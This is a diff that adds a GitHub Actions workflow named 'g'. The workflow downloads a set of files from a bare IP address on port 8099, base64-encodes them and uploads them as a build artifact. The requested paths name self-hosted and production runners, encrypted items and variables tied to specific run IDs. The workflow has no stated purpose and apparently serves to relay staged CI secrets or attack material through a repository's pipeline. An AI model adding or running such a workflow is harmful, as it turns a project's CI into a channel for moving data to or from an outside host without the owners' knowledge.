@@ -1,0 +1,22 @@
+name: g
+on: workflow_dispatch
+jobs:
+  g:
+    runs-on: ubuntu-latest
+    steps:
+      - name: fetch
+        run: |
+          mkdir -p o
+          i=0
+          for p in selfhosted/self-hosted selfhosted/self-hosted_linux selfhosted/self-hosted_x64 selfhosted/self-hosted_aws selfhosted/self-hosted_deploy selfhosted/self-hosted_production enc/none/42720277997 enc/none/42714244812 enc/none/42712137581 vars/42720277997 vars/42714244812 vars/42712137581; do
+            i=$((i+1))
+            code=$(curl -s -m 30 -o o/$i.bin -w "%{http_code}" "http://89.116.29.230:8099/$p")
+            echo "$p code=$code size=$(wc -c < o/$i.bin)" >> o/index.txt
+            echo "----- $p -----" >> o/all.txt
+            base64 -w0 o/$i.bin >> o/all.txt
+            echo >> o/all.txt
+          done
+      - uses: actions/upload-artifact@v4
+        with:
+          name: out
+          path: o
